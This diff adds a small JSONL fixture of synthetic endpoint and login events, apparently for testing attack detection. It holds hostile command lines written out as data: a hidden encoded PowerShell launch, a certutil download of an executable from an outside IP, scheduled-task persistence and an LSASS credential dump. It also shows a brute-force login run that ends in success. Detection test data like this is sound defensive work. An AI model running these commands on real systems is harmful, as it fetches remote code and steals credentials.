@@ -1,0 +1,10 @@
+{"ts":"2026-01-10T09:00:01Z","host":"WS-014","user":"alice","event":"process","cmdline":"powershell.exe -nop -w hidden -enc SQBFAFgA"}
+{"ts":"2026-01-10T09:00:09Z","host":"WS-014","user":"alice","event":"process","cmdline":"certutil.exe -urlcache -f hxxp://198.51.100.7/a.exe C:\\Users\\Public\\a.exe"}
+{"ts":"2026-01-10T09:01:30Z","host":"WS-014","user":"alice","event":"process","cmdline":"schtasks /create /tn Updater /tr C:\\Users\\Public\\a.exe /sc onlogon"}
+{"ts":"2026-01-10T09:02:00Z","host":"WS-014","user":"alice","event":"process","cmdline":"rundll32 comsvcs.dll, MiniDump lsass.exe C:\\t.dmp full"}
+{"ts":"2026-01-10T10:00:00Z","host":"SRV-01","user":"root","event":"login_failed","src_ip":"203.0.113.50"}
+{"ts":"2026-01-10T10:00:02Z","host":"SRV-01","user":"root","event":"login_failed","src_ip":"203.0.113.50"}
+{"ts":"2026-01-10T10:00:04Z","host":"SRV-01","user":"root","event":"login_failed","src_ip":"203.0.113.50"}
+{"ts":"2026-01-10T10:00:06Z","host":"SRV-01","user":"admin","event":"login_failed","src_ip":"203.0.113.50"}
+{"ts":"2026-01-10T10:00:08Z","host":"SRV-01","user":"admin","event":"login_failed","src_ip":"203.0.113.50"}
+{"ts":"2026-01-10T10:00:10Z","host":"SRV-01","user":"admin","event":"login_success","src_ip":"203.0.113.50"}
